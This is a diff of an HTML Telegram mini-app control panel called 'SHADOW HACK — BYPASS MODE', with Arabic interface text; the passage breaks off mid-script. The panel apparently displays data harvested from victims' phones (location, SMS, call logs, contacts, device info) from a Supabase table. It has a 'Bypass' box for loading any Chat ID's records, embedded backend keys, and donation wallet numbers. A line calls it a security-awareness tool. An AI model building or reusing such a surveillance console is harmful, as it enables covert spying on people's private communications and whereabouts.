@@ -3,164 +3,766 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>SHADOW HACK — BYPASS MODE</title>
+  <title>SHADOW HACK — لوحة الدعم والتحكم</title>
   <script src="https://telegram.org/js/telegram-web-app.js"></script>
   <style>
-    * { box-sizing: border-box; font-family: system-ui, -apple-system, sans-serif; }
+    :root {
+      --bg: #090406;
+      --bg-2: #14060a;
+      --card: rgba(28, 7, 13, 0.92);
+      --card-2: rgba(45, 10, 19, 0.78);
+      --border: rgba(255, 59, 92, 0.32);
+      --red: #ff2a4b;
+      --red-2: #b80d2c;
+      --glow: rgba(255, 42, 75, 0.36);
+      --text: #fff5f6;
+      --muted: #d09aa3;
+    }
+
+    * {
+      box-sizing: border-box;
+      font-family: system-ui, -apple-system, "Segoe UI", sans-serif;
+      -webkit-tap-highlight-color: transparent;
+    }
+
     body {
       margin: 0;
-      padding: 14px;
-      background: radial-gradient(circle at top, #3b0b19 0%, #120408 65%);
-      color: #fff;
       min-height: 100vh;
+      color: var(--text);
+      background:
+        radial-gradient(circle at 15% 10%, rgba(255, 42, 75, 0.25), transparent 45%),
+        radial-gradient(circle at 85% 90%, rgba(160, 10, 38, 0.28), transparent 50%),
+        linear-gradient(160deg, var(--bg), var(--bg-2));
+      overflow-x: hidden;
     }
-    .wrap { max-width: 460px; margin: 0 auto; display: flex; flex-direction: column; gap: 14px; }
-    .panel {
-      background: rgba(34, 9, 17, 0.92);
-      border: 1px solid rgba(255, 59, 107, 0.25);
-      border-radius: 22px;
+
+    @keyframes fadeSlideIn {
+      from { opacity: 0; transform: translateY(16px) scale(0.98); }
+      to { opacity: 1; transform: translateY(0) scale(1); }
+    }
+
+    @keyframes pulseGlow {
+      0%, 100% { box-shadow: 0 0 0 0 var(--glow); }
+      50% { box-shadow: 0 0 26px 4px var(--glow); }
+    }
+
+    .ico {
+      width: 18px;
+      height: 18px;
+      display: inline-block;
+      vertical-align: middle;
+      flex-shrink: 0;
+    }
+    .ico-lg {
+      width: 24px;
+      height: 24px;
+    }
+
+    .app {
+      max-width: 560px;
+      margin: 0 auto;
+      padding: 18px 14px 40px;
+    }
+
+    .view { display: none; animation: fadeSlideIn 0.32s ease both; }
+    .view.active { display: block; }
+
+    .card {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: 18px;
       padding: 16px;
-      box-shadow: 0 12px 35px rgba(0, 0, 0, 0.45);
+      margin-bottom: 14px;
+      box-shadow: 0 12px 32px rgba(0, 0, 0, 0.45);
     }
+
+    .hero { text-align: center; animation: pulseGlow 3.2s ease-in-out infinite; }
     .badge {
-      display: inline-flex; align-items: center; gap: 6px;
-      margin: 0 auto 10px; padding: 6px 14px; border-radius: 999px;
-      background: rgba(255, 42, 95, 0.14); border: 1px solid rgba(255, 42, 95, 0.35);
-      color: #ff9cb4; font-size: 11px; font-weight: 700; letter-spacing: 0.5px;
-    }
-    .center { text-align: center; }
-    .brand { font-size: 26px; font-weight: 900; margin: 0; letter-spacing: 1px; }
-    .subtitle { font-size: 12px; color: #d8a6b3; margin: 6px 0 14px; }
-
-    .user-card {
-      display: flex; align-items: center; justify-content: space-between;
-      background: rgba(58, 15, 29, 0.7); border: 1px solid rgba(255, 70, 118, 0.22);
-      border-radius: 16px; padding: 12px 14px; margin-bottom: 10px;
-    }
-    .user-title { font-size: 15px; font-weight: 800; }
-    .user-sub { font-size: 12px; color: #d59aa9; margin-top: 2px; }
-    .avatar {
-      width: 44px; height: 44px; border-radius: 50%;
-      border: 2px solid #ff2a5f; display: grid; place-items: center;
-      background: rgba(255, 42, 95, 0.12); font-size: 20px;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      padding: 5px 12px;
+      border-radius: 999px;
+      font-size: 12px;
+      background: rgba(255, 42, 75, 0.18);
+      border: 1px solid rgba(255, 42, 75, 0.5);
+      color: #ff9aa9;
+      margin-bottom: 8px;
     }
 
-    .grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
-    .stat {
-      background: rgba(52, 13, 26, 0.75); border: 1px solid rgba(255, 70, 118, 0.2);
-      border-radius: 16px; padding: 12px;
+    h1 {
+      margin: 0;
+      font-size: 24px;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      text-shadow: 0 0 18px rgba(255, 42, 75, 0.55);
     }
-    .stat.full { grid-column: 1 / -1; margin-top: 10px; }
-    .stat-top { display: flex; justify-content: space-between; align-items: center; font-size: 12px; color: #e2a9b8; }
-    .stat-val { font-size: 15px; font-weight: 800; margin-top: 6px; word-break: break-word; }
+    .subtitle { margin: 6px 0 0; color: var(--muted); font-size: 13px; }
 
-    .ctrl-row { display: flex; gap: 10px; margin-top: 12px; align-items: center; }
-    .refresh-btn {
-      background: linear-gradient(135deg, #ff1e56, #b80d3a);
-      color: #fff; border: 0; border-radius: 14px; padding: 12px 16px;
-      font-size: 14px; font-weight: 800; cursor: pointer; white-space: nowrap;
+    .user-banner {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-top: 14px;
+      padding: 12px;
+      border-radius: 15px;
+      background: #120408;
+      border: 1px solid rgba(255, 42, 75, 0.32);
+      text-align: right;
     }
-    .bypass-input {
-      flex: 1; background: rgba(20, 5, 10, 0.85);
-      border: 1px solid rgba(255, 70, 118, 0.28); border-radius: 14px;
-      padding: 12px; color: #fff; font-size: 13px; outline: none;
+    .user-avatar-wrap {
+      width: 58px;
+      height: 58px;
+      border-radius: 50%;
+      overflow: hidden;
+      border: 2px solid var(--red);
+      background: #24070f;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
     }
-    .ready-txt { text-align: center; font-size: 12px; color: #e4a9b8; margin-top: 10px; }
+    .user-avatar-wrap img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+    .user-name { font-size: 15px; font-weight: 800; color: #fff; }
+    .user-handle { font-size: 12.5px; color: #ff9aa9; margin-top: 2px; direction: ltr; text-align: right; }
 
-    .actions-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
-    .action-btn {
-      background: rgba(56, 14, 28, 0.82); border: 1px solid rgba(255, 70, 118, 0.24);
-      border-radius: 16px; padding: 15px 14px; color: #fff; font-size: 15px;
-      font-weight: 800; display: flex; align-items: center; justify-content: space-between;
+    .meta-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; margin-top: 12px; }
+    .meta-box {
+      background: var(--card-2);
+      border: 1px solid rgba(255, 42, 75, 0.22);
+      border-radius: 12px;
+      padding: 10px 12px;
+      text-align: right;
+    }
+    .meta-label {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 11px;
+      color: var(--muted);
+    }
+    .meta-val { margin-top: 4px; font-size: 13px; font-weight: 700; word-break: break-all; }
+
+    .row { display: flex; gap: 8px; margin-top: 10px; }
+    input {
+      flex: 1;
+      padding: 11px 12px;
+      border-radius: 12px;
+      border: 1px solid var(--border);
+      background: #120509;
+      color: var(--text);
+      outline: none;
+    }
+    input:focus { border-color: var(--red); box-shadow: 0 0 0 3px rgba(255, 42, 75, 0.22); }
+
+    .btn-sync, .back-btn, .copy-btn, .link-btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      border: 0;
+      border-radius: 12px;
+      background: linear-gradient(135deg, var(--red), var(--red-2));
+      color: #fff;
+      font-weight: 700;
       cursor: pointer;
+      padding: 10px 14px;
+      text-decoration: none;
+      transition: transform 0.15s ease;
     }
-    .action-btn:active, .refresh-btn:active { transform: scale(0.98); }
+    .btn-sync:active, .back-btn:active, .copy-btn:active, .link-btn:active { transform: scale(0.96); }
+
+    .services-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+    .service-btn {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      border: 1px solid rgba(255, 42, 75, 0.45);
+      border-radius: 15px;
+      padding: 16px 12px;
+      background: linear-gradient(155deg, rgba(255, 42, 75, 0.24), rgba(75, 8, 22, 0.58));
+      color: #fff;
+      font-size: 15px;
+      font-weight: 800;
+      cursor: pointer;
+      transition: transform 0.16s ease, box-shadow 0.22s ease;
+    }
+    .service-btn:hover { transform: translateY(-3px); box-shadow: 0 10px 24px rgba(255, 42, 75, 0.32); }
+    .service-btn .btn-head { display: inline-flex; align-items: center; gap: 6px; }
+
+    .dev-btn {
+      width: 100%;
+      margin-top: 10px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      border: 1px solid rgba(255, 59, 92, 0.55);
+      border-radius: 15px;
+      padding: 14px 16px;
+      background: linear-gradient(135deg, rgba(255, 42, 75, 0.32), rgba(110, 10, 30, 0.72));
+      color: #fff;
+      font-size: 15px;
+      font-weight: 800;
+      cursor: pointer;
+      transition: transform 0.16s ease, box-shadow 0.22s ease;
+    }
+    .dev-btn:hover { transform: translateY(-2px); box-shadow: 0 10px 24px rgba(255, 42, 75, 0.35); }
+    .dev-btn:active { transform: scale(0.97); }
+
+    .support-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 12px;
+    }
+    .support-title {
+      margin: 0;
+      font-size: 16px;
+      color: #ff8093;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .wallet-list { display: grid; gap: 10px; }
+    .wallet-item {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      background: #120408;
+      border: 1px solid rgba(255, 42, 75, 0.35);
+      border-radius: 14px;
+      padding: 12px;
+    }
+    .wallet-meta { text-align: right; }
+    .wallet-name {
+      display: inline-flex;
+      align-items: center;
+      gap: 7px;
+      font-size: 13px;
+      font-weight: 700;
+      color: #ffc2cb;
+    }
+    .wallet-num {
+      margin-top: 4px;
+      font-size: 15px;
+      font-weight: 800;
+      letter-spacing: 0.6px;
+      color: #fff;
+      direction: ltr;
+      text-align: right;
+    }
+
+    .paypal-soon {
+      margin-top: 10px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      background: rgba(255, 42, 75, 0.12);
+      border: 1px dashed rgba(255, 42, 75, 0.45);
+      border-radius: 12px;
+      padding: 10px 12px;
+      font-size: 12.5px;
+      color: #ffb6c1;
+    }
+
+    .topbar { display: flex; align-items: center; justify-content: space-between; margin-bottom: 14px; }
+    .detail-title {
+      margin: 0;
+      font-size: 17px;
+      color: #ff6b81;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+    }
+    .data-box {
+      background: #0d0306;
+      border: 1px solid rgba(255, 42, 75, 0.35);
+      border-radius: 14px;
+      padding: 14px;
+      margin-top: 10px;
+    }
+    pre { margin: 0; white-space: pre-wrap; word-break: break-word; font-size: 13.5px; line-height: 1.6; }
+    .status { margin-top: 10px; font-size: 12.5px; color: #ff9fb0; min-height: 18px; }
+
+    .dev-profile {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      background: #120408;
+      border: 1px solid rgba(255, 42, 75, 0.35);
+      border-radius: 16px;
+      padding: 14px;
+      margin-bottom: 12px;
+    }
+    .avatar-wrap {
+      width: 76px;
+      height: 76px;
+      border-radius: 50%;
+      overflow: hidden;
+      border: 2px solid var(--red);
+      box-shadow: 0 0 18px rgba(255, 42, 75, 0.4);
+      background: #24070f;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+    .avatar-wrap img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+    .channel-cards {
+      display: grid;
+      gap: 10px;
+      margin-top: 12px;
+    }
+    .channel-box {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      background: #120408;
+      border: 1px solid rgba(255, 42, 75, 0.32);
+      border-radius: 14px;
+      padding: 12px;
+    }
+    .channel-thumb {
+      width: 54px;
+      height: 54px;
+      border-radius: 12px;
+      overflow: hidden;
+      border: 1px solid rgba(255, 42, 75, 0.5);
+      background: #24070f;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+    .channel-thumb img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+    }
+    .channel-info { flex: 1; min-width: 0; }
+    .channel-title { font-size: 13.5px; font-weight: 800; color: #fff; }
+    .channel-url { font-size: 11.5px; color: var(--muted); word-break: break-all; margin-top: 2px; }
+
+    .dev-notice {
+      margin-top: 14px;
+      padding: 12px 14px;
+      border-radius: 14px;
+      background: rgba(255, 42, 75, 0.15);
+      border: 1px solid rgba(255, 42, 75, 0.45);
+      color: #ffd6dc;
+      font-size: 13.5px;
+      font-weight: 700;
+      text-align: center;
+    }
+    .dev-actions {
+      display: flex;
+      gap: 8px;
+      margin-top: 12px;
+      flex-wrap: wrap;
+    }
   </style>
 </head>
 <body>
-  <div class="wrap">
-    <div class="panel">
-      <div class="center">
-        <div class="badge">SHADOW HACK — BYPASS MODE 🔥</div>
-        <h1 class="brand">SHADOW HACK 🔥</h1>
+  <svg width="0" height="0" style="position:absolute" aria-hidden="true">
+    <symbol id="i-flame" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M12 2c2.5 3.5 5 5.6 5 10a5 5 0 0 1-10 0c0-2.4 1.2-4.3 2.5-5.7.2 1.8 1.2 2.7 2.5 2.7V2z"/>
+    </symbol>
+    <symbol id="i-crown" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="m3 7 4.5 5L12 5l4.5 7L21 7l-2 11H5L3 7z"/>
+    </symbol>
+    <symbol id="i-link" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"/>
+      <path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"/>
+    </symbol>
+    <symbol id="i-user" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <circle cx="12" cy="8" r="4"/><path d="M4 20a8 8 0 0 1 16 0"/>
+    </symbol>
+    <symbol id="i-chat" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M21 15a2 2 0 0 1-2 2H7l-4 4V5a2 2 0 0 1 2-2h14a2 2 0 0 1 2 2z"/>
+    </symbol>
+    <symbol id="i-hash" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M4 9h16M4 15h16M10 3 8 21M16 3l-2 18"/>
+    </symbol>
+    <symbol id="i-pulse" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M3 12h4l3-7 4 14 3-7h4"/>
+    </symbol>
+    <symbol id="i-pin" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M12 21s7-6.2 7-11.5a7 7 0 1 0-14 0C5 14.8 12 21 12 21z"/>
+      <circle cx="12" cy="9.5" r="2.5"/>
+    </symbol>
+    <symbol id="i-mail" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <rect x="3" y="5" width="18" height="14" rx="2"/><path d="m3 7 9 6 9-6"/>
+    </symbol>
+    <symbol id="i-phone" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M22 16.9v3a2 2 0 0 1-2.2 2 19.8 19.8 0 0 1-8.6-3.1 19.5 19.5 0 0 1-6-6A19.8 19.8 0 0 1 2.1 4.2 2 2 0 0 1 4.1 2h3a2 2 0 0 1 2 1.7c.1.9.3 1.8.6 2.7a2 2 0 0 1-.4 2.1L8 9.8a16 16 0 0 0 6.2 6.2l1.3-1.3a2 2 0 0 1 2.1-.4c.9.3 1.8.5 2.7.6A2 2 0 0 1 22 16.9z"/>
+    </symbol>
+    <symbol id="i-book" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M4 19.5A2.5 2.5 0 0 1 6.5 17H20"/><path d="M6.5 2H20v20H6.5A2.5 2.5 0 0 1 4 19.5v-15A2.5 2.5 0 0 1 6.5 2z"/>
+    </symbol>
+    <symbol id="i-cpu" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v3M15 2v3M9 19v3M15 19v3M2 9h3M2 15h3M19 9h3M19 15h3"/>
+    </symbol>
+    <symbol id="i-shield" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M12 2 4 6v6c0 5.5 3.4 9.7 8 11 4.6-1.3 8-5.5 8-11V6l-8-4z"/>
+    </symbol>
+    <symbol id="i-wallet" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <rect x="2" y="5" width="20" height="14" rx="3"/><path d="M16 12h6v4h-6a2 2 0 0 1 0-4z"/>
+    </symbol>
+    <symbol id="i-copy" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/>
+    </symbol>
+    <symbol id="i-refresh" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M21 12a9 9 0 1 1-2.6-6.4"/><path d="M21 3v6h-6"/>
+    </symbol>
+    <symbol id="i-clock" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/>
+    </symbol>
+    <symbol id="i-arrow-right" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M5 12h14M13 6l6 6-6 6"/>
+    </symbol>
+    <symbol id="i-external" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+      <path d="M18 13v6a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h6"/>
+      <path d="M15 3h6v6"/><path d="M10 14 21 3"/>
+    </symbol>
+  </svg>
+
+  <div class="app">
+    <section id="homeView" class="view active">
+      <div class="card hero">
+        <div class="badge">
+          <svg class="ico"><use href="#i-flame"/></svg>
+          SHADOW HACK — BYPASS MODE
+        </div>
+        <h1>
+          <svg class="ico ico-lg"><use href="#i-flame"/></svg>
+          SHADOW HACK
+        </h1>
         <p class="subtitle">لوحة التحكم عبر Chat ID ودعم البوت المباشر</p>
-      </div>
 
-      <div class="user-card">
-        <div>
-          <div class="user-title" id="tgName">مستخدم تليجرام</div>
-          <div class="user-sub" id="tgSub">غير متوفر</div>
+        <div class="user-banner">
+          <div class="user-avatar-wrap" id="tgAvatarWrap">
+            <img id="tgAvatarImg" alt="صورة المستخدم" />
+          </div>
+          <div>
+            <div class="user-name" id="tgName">مستخدم تليجرام</div>
+            <div class="user-handle" id="tgUsername">غير متوفر</div>
+          </div>
         </div>
-        <div class="avatar">👤</div>
-      </div>
 
-      <div class="grid-2">
-        <div class="stat">
-          <div class="stat-top"><span>يوزر المطور</span><span>🔗</span></div>
-          <div class="stat-val" id="devUser">@S_7_Y6</div>
+        <div class="meta-grid">
+          <div class="meta-box">
+            <div class="meta-label"><svg class="ico"><use href="#i-crown"/></svg> المطور</div>
+            <div class="meta-val">𝑺𝑯𝑨𝑫𝑶𝑾 𝑬𝑳 𝒀𝑶𝑼𝑻𝑼𝑩𝑬𝑹</div>
+          </div>
+          <div class="meta-box">
+            <div class="meta-label"><svg class="ico"><use href="#i-link"/></svg> يوزر المطور</div>
+            <div class="meta-val">@S_7_Y6</div>
+          </div>
+          <div class="meta-box">
+            <div class="meta-label"><svg class="ico"><use href="#i-chat"/></svg> Chat ID</div>
+            <div class="meta-val" id="chatIdDisplay">—</div>
+          </div>
+          <div class="meta-box">
+            <div class="meta-label"><svg class="ico"><use href="#i-hash"/></svg> رقم الإرسال</div>
+            <div class="meta-val" id="subIdDisplay">—</div>
+          </div>
+          <div class="meta-box" style="grid-column: 1 / -1;">
+            <div class="meta-label"><svg class="ico"><use href="#i-pulse"/></svg> الحالة / الوقت</div>
+            <div class="meta-val" id="statusMetaDisplay">—</div>
+          </div>
         </div>
-        <div class="stat">
-          <div class="stat-top"><span>المطور</span><span>👑</span></div>
-          <div class="stat-val" id="devName">SHADOW EL YOUTUBER</div>
+
+        <div class="row">
+          <input id="chatIdInput" type="number" placeholder="اكتب Chat ID هنا (Bypass)" />
+          <button class="btn-sync" id="syncBtn">
+            <svg class="ico"><use href="#i-refresh"/></svg>
+            تحديث
+          </button>
         </div>
-        <div class="stat">
-          <div class="stat-top"><span># رقم الإرسال</span><span></span></div>
-          <div class="stat-val" id="submissionId">-</div>
+        <div class="status" id="statusMsg">جاهز...</div>
+      </div>
+
+      <div class="card">
+        <div class="services-grid">
+          <button class="service-btn" data-key="location">
+            <span class="btn-head"><svg class="ico"><use href="#i-pin"/></svg> Location</span>
+          </button>
+          <button class="service-btn" data-key="sms">
+            <span class="btn-head"><svg class="ico"><use href="#i-mail"/></svg> SMS</span>
+          </button>
+          <button class="service-btn" data-key="call">
+            <span class="btn-head"><svg class="ico"><use href="#i-phone"/></svg> Call</span>
+          </button>
+          <button class="service-btn" data-key="contact">
+            <span class="btn-head"><svg class="ico"><use href="#i-book"/></svg> Contact</span>
+          </button>
+          <button class="service-btn" data-key="info_phone">
+            <span class="btn-head"><svg class="ico"><use href="#i-cpu"/></svg> Info Phone</span>
+          </button>
+          <button class="service-btn" data-key="check">
+            <span class="btn-head"><svg class="ico"><use href="#i-shield"/></svg> Check</span>
+          </button>
         </div>
-        <div class="stat">
-          <div class="stat-top"><span>Chat ID</span><span>💬</span></div>
-          <div class="stat-val" id="chatIdVal">-</div>
+
+        <button class="dev-btn" id="openDevBtn">
+          <svg class="ico"><use href="#i-crown"/></svg>
+          معلومات المطور
+        </button>
+      </div>
+
+      <div class="card">
+        <div class="support-header">
+          <h2 class="support-title">
+            <svg class="ico"><use href="#i-wallet"/></svg>
+            دعم البوت والمحافظ
+          </h2>
+          <button class="copy-btn" id="copyAllSupportBtn">
+            <svg class="ico"><use href="#i-copy"/></svg>
+            نسخ الكل
+          </button>
         </div>
+
+        <div class="wallet-list">
+          <div class="wallet-item">
+            <div class="wallet-meta">
+              <div class="wallet-name"><svg class="ico"><use href="#i-wallet"/></svg> فودافون كاش</div>
+              <div class="wallet-num" id="vfCashNum">01006857640</div>
+            </div>
+            <button class="copy-btn" data-copy="01006857640">
+              <svg class="ico"><use href="#i-copy"/></svg>
+              نسخ
+            </button>
+          </div>
+
+          <div class="wallet-item">
+            <div class="wallet-meta">
+              <div class="wallet-name"><svg class="ico"><use href="#i-wallet"/></svg> اتصالات كاش</div>
+              <div class="wallet-num" id="etCashNum">01131429243</div>
+            </div>
+            <button class="copy-btn" data-copy="01131429243">
+              <svg class="ico"><use href="#i-copy"/></svg>
+              نسخ
+            </button>
+          </div>
+        </div>
+
+        <div class="paypal-soon">
+          <svg class="ico"><use href="#i-clock"/></svg>
+          <span>قريباً سوف يتوفر دفع PayPal</span>
+        </div>
+
+        <div class="status" id="supportStatus"></div>
+      </div>
+    </section>
+
+    <section id="detailView" class="view">
+      <div class="topbar">
+        <button class="back-btn" id="backBtn">
+          <svg class="ico"><use href="#i-arrow-right"/></svg>
+          رجوع
+        </button>
+        <h2 class="detail-title" id="detailTitle">تفاصيل الخدمة</h2>
+      </div>
+      <div class="card">
+        <div class="meta-grid">
+          <div class="meta-box"><div class="meta-label"><svg class="ico"><use href="#i-chat"/></svg> Chat ID</div><div class="meta-val" id="detailChatId">—</div></div>
+          <div class="meta-box"><div class="meta-label"><svg class="ico"><use href="#i-hash"/></svg> رقم الإرسال</div><div class="meta-val" id="detailSubId">—</div></div>
+          <div class="meta-box"><div class="meta-label"><svg class="ico"><use href="#i-clock"/></svg> الوقت</div><div class="meta-val" id="detailTime">—</div></div>
+          <div class="meta-box"><div class="meta-label"><svg class="ico"><use href="#i-pulse"/></svg> الحالة</div><div class="meta-val" id="detailStatus">—</div></div>
+        </div>
+        <div class="data-box"><pre id="detailContent">جاري التحميل...</pre></div>
+        <div class="status" id="detailNote"></div>
+      </div>
+    </section>
+
+    <section id="devView" class="view">
+      <div class="topbar">
+        <button class="back-btn" id="devBackBtn">
+          <svg class="ico"><use href="#i-arrow-right"/></svg>
+          رجوع
+        </button>
+        <h2 class="detail-title">
+          <svg class="ico"><use href="#i-crown"/></svg>
+          معلومات المطور
+        </h2>
       </div>
 
-      <div class="stat full">
-        <div class="stat-top"><span>الحالة / الوقت</span><span>📈</span></div>
-        <div class="stat-val" id="statusTimeVal">-</div>
-      </div>
+      <div class="card">
+        <div class="dev-profile">
+          <div class="avatar-wrap" id="devAvatarWrap">
+            <img id="devAvatarImg" alt="صورة المطور" />
+          </div>
+          <div>
+            <div style="font-size:16px;font-weight:800;">𝑺𝑯𝑨𝑫𝑶𝑾 𝑬𝑳 𝒀𝑶𝑼𝑻𝑼𝑩𝑬𝑹</div>
+            <div style="font-size:13px;color:#ff9aa9;margin-top:3px;">@S_7_Y6</div>
+          </div>
+        </div>
 
-      <div class="ctrl-row">
-        <button class="refresh-btn" type="button" onclick="loadLatest()">↻ تحديث</button>
-        <input class="bypass-input" id="bypassInput" type="text" placeholder="اكتب Chat ID هنا (Bypass)" />
-      </div>
+        <div class="channel-cards">
+          <div class="channel-box">
+            <div class="channel-thumb" id="tgThumbWrap">
+              <img id="tgThumbImg" alt="صورة قناة التليجرام" />
+            </div>
+            <div class="channel-info">
+              <div class="channel-title">قناة التليجرام</div>
+              <div class="channel-url">https://t.me/saif_elyoutube</div>
+            </div>
+            <a class="link-btn" href="https://t.me/saif_elyoutube" target="_blank" rel="noopener noreferrer">
+              <svg class="ico"><use href="#i-external"/></svg>
+              فتح
+            </a>
+          </div>
 
-      <div class="ready-txt" id="readyText">جاهز...</div>
-    </div>
+          <div class="channel-box">
+            <div class="channel-thumb" id="ytThumbWrap">
+              <img id="ytThumbImg" alt="صورة قناة اليوتيوب" />
+            </div>
+            <div class="channel-info">
+              <div class="channel-title">قناة اليوتيوب</div>
+              <div class="channel-url">https://www.youtube.com/@saif_elyoutuber</div>
+            </div>
+            <a class="link-btn" href="https://www.youtube.com/@saif_elyoutuber" target="_blank" rel="noopener noreferrer">
+              <svg class="ico"><use href="#i-external"/></svg>
+              فتح
+            </a>
+          </div>
+        </div>
 
-    <div class="panel">
-      <div class="actions-grid">
-        <button class="action-btn" type="button" onclick="sendAction('SMS')"><span>SMS</span><span>✉️</span></button>
-        <button class="action-btn" type="button" onclick="sendAction('Location')"><span>Location</span><span>📍</span></button>
-        <button class="action-btn" type="button" onclick="sendAction('Contacts')"><span>Contacts</span><span>👥</span></button>
-        <button class="action-btn" type="button" onclick="sendAction('Call')"><span>Call</span><span>📞</span></button>
-        <button class="action-btn" type="button" onclick="sendAction('Check')"><span>Check</span><span>⭕</span></button>
-        <button class="action-btn" type="button" onclick="sendAction('Info Phone')"><span>Info Phone</span><span>⚙️</span></button>
+        <div class="dev-actions">
+          <button class="copy-btn" id="copyChannelBtn">
+            <svg class="ico"><use href="#i-copy"/></svg>
+            نسخ رابط التليجرام
+          </button>
+          <button class="copy-btn" id="copyYoutubeBtn">
+            <svg class="ico"><use href="#i-copy"/></svg>
+            نسخ رابط اليوتيوب
+          </button>
+        </div>
+
+        <div class="dev-notice">
+          <svg class="ico"><use href="#i-shield"/></svg>
+          تم صنع هذا البوت للتوعية الأمنية
+        </div>
+        <div class="status" id="devStatus"></div>
       </div>
-    </div>
+    </section>
   </div>
 
   <script>
     const SUPABASE_URL = "https://ajfayvvsbabgynatmiwe.supabase.co";
-    const SUPABASE_KEY = "sb_publishable_CrfjWkqp-rjCRBgJYaUaxQ_zJsin_-9";
+    const SUPABASE_PUBLISHABLE_KEY = "sb_publishable_CrfjWkqp-rjCRBgJYaUaxQ_zJsin_-9";
     const DEFAULT_CHAT_ID = "6824501218";
 
-    let latestRow = null;
+    const DEV_AVATAR_URL = "https://i.ibb.co/zhxYSd2b/71165c83ad7dcf681fc349dc2ab5ce6a.jpg";
+    const CHANNEL_AVATAR_URL = "https://i.ibb.co/GQ903yGC/6fc03a360563dfe9f22646bcfcadded2.jpg";
 
-    function getActiveChatId() {
-      const manual = document.getElementById("bypassInput").value.trim();
-      if (manual) return manual;
+    const SUPPORT_WALLETS = {
+      vodafone: "01006857640",
+      etisalat: "01131429243",
+    };
 
-      const params = new URLSearchParams(window.location.search);
-      const fromQuery = params.get("chat_id");
-      if (fromQuery && fromQuery.trim()) return fromQuery.trim();
+    const DEV_INFO = {
+      name: "𝑺𝑯𝑨𝑫𝑶𝑾 𝑬𝑳 𝒀𝑶𝑼𝑻𝑼𝑩𝑬𝑹",
+      username: "@S_7_Y6",
+      channelUrl: "https://t.me/saif_elyoutube",
+      youtubeUrl: "https://www.youtube.com/@saif_elyoutuber",
+      notice: "تم صنع هذا البوت للتوعية الأمنية",
+    };
 
-      const tgUser = window.Telegram?.WebApp?.initDataUnsafe?.user;
-      if (tgUser?.id) return String(tgUser.id);
+    // مطابقة أعمدة جدول user_submissions الفعلية (tv1 - tv5)
+    const SERVICE_MAP = {
+      location:   { label: "Location",   icon: "i-pin",    field: "tv1" },
+      sms:        { label: "SMS",        icon: "i-mail",   field: "tv2" },
+      call:       { label: "Call",       icon: "i-phone",  field: "tv3" },
+      contact:    { label: "Contact",    icon: "i-book",   field: "tv4" },
+      info_phone: { label: "Info Phone", icon: "i-cpu",    field: "tv5" },
+      check:      { label: "Check",      icon: "i-shield", field: null },
+    };
 
-      return DEFAULT_CHAT_ID;
+    function supabaseHeaders(extra = {}) {
+      const headers = {
+        apikey: SUPABASE_PUBLISHABLE_KEY,
